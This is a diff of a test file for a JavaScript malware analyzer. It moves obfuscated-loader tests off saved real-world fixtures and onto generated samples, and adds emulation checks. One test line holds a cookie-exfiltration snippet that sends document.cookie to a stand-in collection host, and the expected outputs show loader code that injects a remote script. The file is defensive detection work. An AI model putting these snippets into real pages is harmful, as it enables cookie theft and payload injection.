@@ -7,6 +7,7 @@ import { fileURLToPath } from 'node:url';
 import { parse } from 'acorn';
 import { analyze, extractIndicators } from '../src/index.js';
 import { emulate, analyzeWithEmulation } from '../src/emulate.js';
+import { selfDefiningLoader, wrappedLoader } from './helpers/obfuscated.js';
 
 const read = (path) => readFileSync(new URL(path, import.meta.url), 'utf8');
 const ids = (report) => report.findings.map((finding) => finding.id);
@@ -385,9 +386,13 @@ test('every rule reads another name for the document as the document', () => {
   assert.ok(!ids(analyze("(function (d) { d.title = 'x'; })(document); function f(d) { fetch('https://collect.example.net/c?' + d.cookie); }")).includes('data-exfiltration'));
 });
 
-// Both fixtures below are real injected loaders with the host swapped for an example name.
-test('encoder output: a Base64 accessor beside an RC4 one, and a tag name passed as an argument', () => {
-  const report = analyze(read('./fixtures/encoded/obfuscator-selfdefining-rc4.js.txt'));
+// Both samples below are built by test/helpers/obfuscated.js from loaders written for these tests.
+test('encoder output: a Base64 accessor beside an RC4 one, and a tag name passed as an argument', async () => {
+  const source = selfDefiningLoader();
+  // The sample does what it is read as doing when it really runs.
+  const ran = await emulate(source);
+  assert.ok(ran.events.some((event) => event.kind === 'script' && event.url === 'https://cdn.collect.example.net/loader'), JSON.stringify(ran.events));
+  const report = analyze(source);
   assert.match(report.deobfuscated.code, /\(window,document,"script","https:\/\/cdn\.collect\.example\.net\/loader"\)/);
   assert.doesNotMatch(report.deobfuscated.code, /parseInt|abcdefghijklmnopqrstuvwxyzABCDEF/);
   assert.ok(parses(report.deobfuscated.code));
@@ -396,7 +401,7 @@ test('encoder output: a Base64 accessor beside an RC4 one, and a tag name passed
 });
 
 test('encoder output: lookups behind wrapper functions with offsets written as arithmetic are read', async () => {
-  const source = read('./fixtures/encoded/obfuscator-wrappers-rc4.js.txt');
+  const source = wrappedLoader();
   const report = analyze(source);
   assert.deepEqual(report.indicators.urls, ['https://cdn.collect-tasks.example.net/ld']);
   assert.match(report.deobfuscated.code, /"script"/);
